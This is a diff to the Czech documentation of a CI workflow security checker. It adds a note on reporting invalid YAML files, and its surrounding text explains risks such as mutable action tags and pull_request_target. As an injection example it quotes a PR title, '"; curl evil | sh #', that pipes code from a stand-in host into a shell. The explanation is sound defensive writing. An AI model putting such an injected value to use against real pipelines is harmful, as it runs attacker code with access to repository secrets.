@@ -41,6 +41,8 @@ GitHub Actions, Forgejo a Gitea:
 
 **Známé zranitelné nebo kompromitované verze akcí** (např. `tj-actions/changed-files@v45`) hlásí `deps-vulnerable` podle OSV.dev (ekosystém GitHub Actions) – je potřeba síť.
 
+Workflow a konfigurace GitLab CI, Woodpecker a Drone, které nejsou platný YAML, se ohlásí jako `scan-incomplete` se seznamem souborů – kontrola jejich obsah neviděla.
+
 ## Proč to vadí
 
 Tag akce (`@v4`) může autor akce – nebo útočník, který převezme jeho účet – kdykoli přesunout na jiný kód, a ten pak běží s přístupem k tvým tajemstvím (případ `tj-actions/changed-files`, 2025). `pull_request_target` běží s právy repa, takže checkout kódu z cizího PR mu tato práva předá. Výraz `${{ … }}` v `run:` se vloží do shellu dřív, než se spustí – název PR `"; curl evil | sh #` se tak vykoná. Self-hosted runner ve veřejném repu nechá cizí PR spustit kód na tvém stroji.
